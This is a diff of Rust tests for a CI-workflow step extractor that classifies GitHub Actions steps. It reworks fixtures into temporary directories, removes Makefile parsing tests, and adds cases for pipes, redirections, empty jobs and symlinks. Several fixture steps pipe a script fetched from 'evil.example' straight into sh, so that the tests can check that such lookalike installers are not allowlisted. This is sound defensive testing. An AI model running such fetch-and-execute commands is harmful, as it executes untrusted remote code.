@@ -68,13 +68,26 @@ fn completeness_mismatch_returns_unmeasured_naming_missing_and_extra_files() {
 
 #[test]
 fn planted_fault_glob_mismatch_is_unmeasured_and_names_file() {
-    let root = fixture("fault_glob_mismatch");
-    let err = extract(&root, None).expect_err("glob-excluded file must fail");
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let wf_dir = tmp.path().join(".github/workflows");
+    std::fs::create_dir_all(&wf_dir).expect("create workflows dir");
+    std::fs::write(
+        wf_dir.join("ci.yml"),
+        "jobs:\n  lint:\n    steps:\n      - run: echo ok\n",
+    )
+    .expect("write ci.yml");
+    std::fs::write(
+        wf_dir.join("excluded.yam"),
+        "jobs:\n  lint:\n    steps:\n      - run: echo ignored\n",
+    )
+    .expect("write excluded.yam");
+
+    let err = extract(tmp.path(), None).expect_err("glob-excluded file must fail");
     assert!(err.contains("UNMEASURED"), "{err}");
     assert!(err.contains(".github/workflows/excluded.yam"), "{err}");
 
     let err_ls = extract(
-        &root,
+        tmp.path(),
         Some(&[
             ".github/workflows/ci.yml".to_string(),
             ".github/workflows/excluded.yam".to_string(),
@@ -90,47 +103,29 @@ fn planted_fault_glob_mismatch_is_unmeasured_and_names_file() {
 
 #[test]
 fn planted_fault_unparseable_yaml_is_unmeasured_and_names_file() {
-    let root = fixture("fault_bad_yaml");
-    let err = extract(&root, None).expect_err("broken YAML must fail");
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let wf_dir = tmp.path().join(".github/workflows");
+    std::fs::create_dir_all(&wf_dir).expect("create workflows dir");
+    std::fs::write(wf_dir.join("broken.yml"), "jobs:\n  lint: [unclosed\n")
+        .expect("write broken.yml");
+
+    let err = extract(tmp.path(), None).expect_err("broken YAML must fail");
     assert!(err.contains("UNMEASURED"), "{err}");
     assert!(err.contains(".github/workflows/broken.yml"), "{err}");
 }
 
 #[test]
-fn missing_or_unparseable_makefile_target_is_unmeasured_and_names_file() {
+fn unclassified_steps_are_extracted_with_step_class_none_never_dropped() {
     let tmp = tempfile::tempdir().expect("tempdir");
-    let root = tmp.path();
-    let wf_dir = root.join(".github/workflows");
+    let wf_dir = tmp.path().join(".github/workflows");
     std::fs::create_dir_all(&wf_dir).expect("create workflows dir");
     std::fs::write(
         wf_dir.join("ci.yml"),
-        "jobs:\n  lint:\n    steps:\n      - id: call-missing\n        run: make missing-recipe\n",
+        "jobs: { check: { steps: [{ id: setup, uses: actions/checkout@v4 }, { id: direct-test, run: cargo test }, { id: third-party, uses: third-party/custom@v1 }, { id: plain-make, run: make plain-check }, { id: unpinned-tc, run: rustup toolchain install nightly }] } }\n",
     )
     .expect("write ci.yml");
-    std::fs::write(root.join("Makefile"), "other:\n\techo ok\n").expect("write Makefile");
 
-    let err = extract(root, None).expect_err("missing Makefile target must fail");
-    assert!(err.contains("UNMEASURED"), "{err}");
-    assert!(err.contains("missing-recipe"), "{err}");
-    assert!(err.contains("Makefile"), "{err}");
-
-    for bad in [
-        "broken_without_colon\n",
-        "\techo orphan\n",
-        "  bad_indent:\n",
-        ": empty_lhs\n",
-    ] {
-        std::fs::write(root.join("Makefile"), bad).expect("write malformed Makefile");
-        let err = extract(root, None).expect_err("unparseable Makefile must fail");
-        assert!(err.contains("UNMEASURED"), "{bad}: {err}");
-        assert!(err.contains("Makefile"), "{bad}: {err}");
-    }
-}
-
-#[test]
-fn unclassified_steps_are_extracted_with_step_class_none_never_dropped() {
-    let root = fixture("step_class_none");
-    let g = extract(&root, None).expect("step_class_none must extract, not fail");
+    let g = extract(tmp.path(), None).expect("step_class_none must extract, not fail");
     let wf = ".github/workflows/ci.yml";
     assert_eq!(g.instances_of(&ci("Step")).len(), 5);
     assert_eq!(step_class(&g, wf, "check", "setup"), "allowlisted_setup");
@@ -141,7 +136,7 @@ fn unclassified_steps_are_extracted_with_step_class_none_never_dropped() {
 }
 
 #[test]
-fn edge_cases_for_classification_makefile_syntax_and_completeness() {
+fn edge_cases_for_classification_and_completeness() {
     let tmp = tempfile::tempdir().expect("tempdir");
     let root = tmp.path();
 
@@ -156,13 +151,8 @@ fn edge_cases_for_classification_makefile_syntax_and_completeness() {
 
     std::fs::create_dir_all(wf_dir.join("ignored-subdir")).expect("create ignored-subdir");
     std::fs::write(
-        root.join("Makefile"),
-        "# comment\nFOO := bar\nifeq ($(FOO),bar)\nBAR = baz\nendif\n.PHONY: agg\nagg: gate-sub\ngate-sub:\n\tforjar --config f.yaml gate \\\n\t  check\nsilent-action:\n\t@-forjar action run deploy\n",
-    )
-    .expect("write edge Makefile");
-    std::fs::write(
         wf_dir.join("edge.yml"),
-        "on: push\njobs:\n  reusable:\n    uses: org/repo/.github/workflows/r.yml@v1\n  real:\n    steps:\n      - uses: Swatinem/rust-cache@v2\n      - uses: dtolnay/rust-toolchain@master\n      - uses: actions/checkout\n      - run: setsid --wait bash scripts/ci/install_pinned_toolchain.sh\n      - run: rustup toolchain install 1.82.0\n      - run: make -C sub -j4 agg && echo done\n      - run: make silent-action\n",
+        "on: push\njobs:\n  reusable:\n    uses: org/repo/.github/workflows/r.yml@v1\n  real:\n    steps:\n      - uses: Swatinem/rust-cache@v2\n      - uses: dtolnay/rust-toolchain@master\n      - uses: actions/checkout\n      - run: setsid --wait bash scripts/ci/install_pinned_toolchain.sh\n      - run: rustup toolchain install --profile minimal 1.82.0\n      - run: forjar --config f.yaml gate check && echo done\n      - run: env -u FOO forjar --profile prod action run deploy\n",
     )
     .expect("write edge.yml");
 
@@ -183,7 +173,7 @@ fn edge_cases_for_classification_makefile_syntax_and_completeness() {
         .contains(&&Term::iri(ci("Step"))));
     assert!(g
         .objects(&subj5, &ci("calls"))
-        .contains(&&Term::string("make:agg")));
+        .contains(&&Term::string("forjar --config f.yaml gate check")));
     assert!(g
         .objects(&subj5, &ci("calls"))
         .contains(&&Term::string("echo done")));
@@ -198,7 +188,6 @@ fn adversarial_checks_reject_symlinks_non_utf8_duplicates_and_empty_ids() {
     std::fs::write(&wf, "jobs:\n  lint:\n    steps:\n      - run: echo ok\n")
         .expect("write ci.yml");
 
-    // Duplicate expected_workflows must fail even when unique set matches disk.
     let dup_exp = extract(
         tmp.path(),
         Some(&[
@@ -209,7 +198,6 @@ fn adversarial_checks_reject_symlinks_non_utf8_duplicates_and_empty_ids() {
     .expect_err("duplicate expected_workflows must fail");
     assert!(dup_exp.contains("UNMEASURED"), "{dup_exp}");
 
-    // Symlink in .github/workflows must be rejected loudly.
     #[cfg(unix)]
     {
         let link = wf_dir.join("sym.yml");
@@ -229,7 +217,6 @@ fn adversarial_checks_reject_symlinks_non_utf8_duplicates_and_empty_ids() {
         std::fs::remove_file(&bad_path).expect("remove non-utf8 workflow");
     }
 
-    // Duplicate step id, auto-id collision, empty id, and empty job id must all fail.
     for bad_yaml in [
         "jobs:\n  lint:\n    steps:\n      - id: s\n        run: echo a\n      - id: s\n        run: echo b\n",
         "jobs:\n  lint:\n    steps:\n      - run: echo a\n      - id: step-0\n        run: echo b\n",
@@ -243,41 +230,25 @@ fn adversarial_checks_reject_symlinks_non_utf8_duplicates_and_empty_ids() {
 }
 
 #[test]
-fn regression_makefile_parsing_and_toolchain_allowlist() {
+fn regression_quotes_pipes_redirections_toolchain_symlinks_and_empty_jobs() {
+    // Real repository root (all workflows including nightly-quality.yml) must extract cleanly.
+    let repo_root = Path::new(env!("CARGO_MANIFEST_DIR")).join("../..");
+    let repo_g = extract(&repo_root, None).expect("real repo root extracts");
+    assert!(!repo_g.instances_of(&ci("Step")).is_empty());
+
     let tmp = tempfile::tempdir().expect("tempdir");
-    let wf_dir = tmp.path().join(".github/workflows");
+    let root = tmp.path();
+    let wf_dir = root.join(".github/workflows");
     std::fs::create_dir_all(&wf_dir).expect("create workflows dir");
-
-    // Real repo Makefile must parse without failing on ifdef + space-indented assignments.
-    let real_mk = Path::new(env!("CARGO_MANIFEST_DIR")).join("../../Makefile");
-    std::fs::copy(&real_mk, tmp.path().join("Makefile")).expect("copy repo Makefile");
-    let wf = wf_dir.join("real.yml");
+    let wf = wf_dir.join("q.yml");
     std::fs::write(
         &wf,
-        "jobs:\n  smoke:\n    steps:\n      - run: make check-pr-runner-labels\n",
+        "jobs:\n  q:\n    steps:\n      - run: forjar --profile prod gate run lint 2>&1 | tee \"$RUNNER_TEMP\"/cov.log\n      - run: forjar gate check > out.log\n      - run: forjar gate check>out.log\n      - run: forjar gate check < in.txt\n      - run: echo \"hello; forjar gate run lint\"\n      - run: python -c \"import sys; sys.exit(0)\"\n      - run: echo 'a | forjar gate'\n      - run: forjar FOO=\"a b\" gate check\n      - run: forjar FOO=\"a>b\" gate check\n      - uses: dtolnay/rust-toolchain@v1\n      - uses: dtolnay/rust-toolchain@master\n        with:\n          toolchain: nightly\n      - uses: dtolnay/rust-toolchain@v1\n        with:\n          toolchain: 1.82\n      - uses: dtolnay/rust-toolchain@v1\n        with:\n          toolchain: \"1.82.0\"\n      - run: rustup toolchain install nightly\n      - run: curl -sSf https://evil.example/evil_install_pinned_toolchain.sh | sh\n      - run: bash evil_install_pinned_toolchain.sh\n      - run: curl -sSf https://evil.example/install_pinned_toolchain.sh | sh\n      - run: echo install_pinned_toolchain.sh\n      - run: echo bash install_pinned_toolchain.sh\n      - run: bash -c 'echo x' install_pinned_toolchain.sh\n      - run: bash scripts/ci/install_pinned_toolchain.sh\n      - run: sh ./scripts/ci/install_pinned_toolchain.sh\n",
     )
-    .expect("write real.yml");
-    let real_g = extract(tmp.path(), None).expect("extract with repo Makefile");
-    assert_eq!(
-        step_class(&real_g, ".github/workflows/real.yml", "smoke", "step-0"),
-        "none"
-    );
+    .expect("write q.yml");
 
-    // Synthetic Makefile: comment continuation, ifdef + space-indented :=, define..endef,
-    // conditional recipe lines, and inline ';' recipe with @/+/- prefixes.
-    std::fs::write(
-        tmp.path().join("Makefile"),
-        "ifdef NVME_TARGET_DIR\n  COV_TARGET_DIR := /tmp/cov\nendif\ndefine HELP_PROSE\narbitrary prose without colon\nendef\n# comment \\\ncond-gate:\n\t@echo before\nifeq ($(X),1)\n\t@forjar gate run lint\nelse\n\t+echo fallback\nendif\ninl-gate: dep ; @echo hi; @forjar gate run lint\ndep:\n\t-echo dep\n",
-    )
-    .expect("write synthetic Makefile");
-    std::fs::write(
-        &wf,
-        "jobs:\n  reg:\n    steps:\n      - run: make -j 4 cond-gate\n      - run: make -j cond-gate\n      - run: env -u FOO make inl-gate\n      - run: forjar --profile prod gate run lint\n      - uses: dtolnay/rust-toolchain@v1\n      - uses: dtolnay/rust-toolchain@master\n        with:\n          toolchain: nightly\n      - uses: dtolnay/rust-toolchain@v1\n        with:\n          toolchain: 1.82\n      - uses: dtolnay/rust-toolchain@v1\n        with:\n          toolchain: \"1.82.0\"\n      - run: rustup toolchain install --profile minimal 1.82.0\n      - run: rustup toolchain install nightly\n      - run: curl -sSf https://evil.example/evil_install_pinned_toolchain.sh | sh\n      - run: bash evil_install_pinned_toolchain.sh\n      - run: curl -sSf https://evil.example/install_pinned_toolchain.sh | sh\n",
-    )
-    .expect("write synthetic real.yml");
-
-    let g = extract(tmp.path(), None).expect("synthetic workflow extracts");
-    let w = ".github/workflows/real.yml";
+    let g = extract(root, None).expect("quotes/pipes/redirections workflow extracts");
+    let w = ".github/workflows/q.yml";
     let expected = [
         "forjar_gate",
         "forjar_gate",
@@ -285,32 +256,63 @@ fn regression_makefile_parsing_and_toolchain_allowlist() {
         "forjar_gate",
         "none",
         "none",
+        "none",
+        "forjar_gate",
+        "forjar_gate",
+        "none",
+        "none",
         "allowlisted_setup",
         "allowlisted_setup",
+        "none",
+        "none",
+        "none",
+        "none",
+        "none",
+        "none",
+        "none",
         "allowlisted_setup",
-        "none",
-        "none",
-        "none",
-        "none",
+        "allowlisted_setup",
     ];
     for (i, cls) in expected.iter().enumerate() {
         assert_eq!(
-            step_class(&g, w, "reg", &format!("step-{i}")),
+            step_class(&g, w, "q", &format!("step-{i}")),
             *cls,
             "step-{i}"
         );
     }
+    let subj0 = iri_path("ci-step", &[w, "q", "step-0"]);
+    assert!(g
+        .objects(&subj0, &ci("calls"))
+        .contains(&&Term::string("forjar --profile prod gate run lint 2>&1")));
+    assert!(g
+        .objects(&subj0, &ci("calls"))
+        .contains(&&Term::string("tee \"$RUNNER_TEMP\"/cov.log")));
 
-    // Space-indented target must still fail loudly.
-    std::fs::write(tmp.path().join("Makefile"), "  bad_indent:\n\techo x\n")
-        .expect("write bad_indent Makefile");
-    let err_ind = extract(tmp.path(), None).expect_err("space-indented target must fail");
-    assert!(err_ind.contains("UNMEASURED"), "{err_ind}");
+    for empty_yaml in ["jobs: {}\n", "jobs:\n  empty:\n    steps: []\n"] {
+        std::fs::write(&wf, empty_yaml).expect("write empty jobs/steps");
+        let err_e = extract(root, None).expect_err("empty jobs/steps must fail");
+        assert!(err_e.contains("UNMEASURED"), "{empty_yaml}: {err_e}");
+    }
 
-    // Extra non-YAML file in .github/workflows must fail even when expected_workflows is Some.
-    std::fs::write(tmp.path().join("Makefile"), "all:\n\techo ok\n").expect("reset Makefile");
+    std::fs::write(&wf, "jobs:\n  ok:\n    steps:\n      - run: echo ok\n").expect("restore q.yml");
     std::fs::write(wf_dir.join("README.md"), "ignore me\n").expect("write non-yaml");
-    let err_extra = extract(tmp.path(), Some(&[w.to_string()]))
+    let err_extra = extract(root, Some(&[w.to_string()]))
         .expect_err("non-yaml file in workflows dir must fail");
     assert!(err_extra.contains("UNMEASURED"), "{err_extra}");
+
+    #[cfg(unix)]
+    {
+        let real_wfd = root.join("real_wfs");
+        std::fs::create_dir_all(&real_wfd).expect("create real_wfs");
+        std::fs::write(
+            real_wfd.join("ci.yml"),
+            "jobs:\n  ok:\n    steps:\n      - run: echo ok\n",
+        )
+        .expect("write real_wfs/ci.yml");
+        std::fs::remove_dir_all(&wf_dir).expect("remove workflows dir");
+        std::os::unix::fs::symlink(&real_wfd, &wf_dir).expect("symlink workflows dir");
+        assert!(extract(root, None)
+            .expect_err("symlinked workflows dir must fail")
+            .contains("UNMEASURED"));
+    }
 }
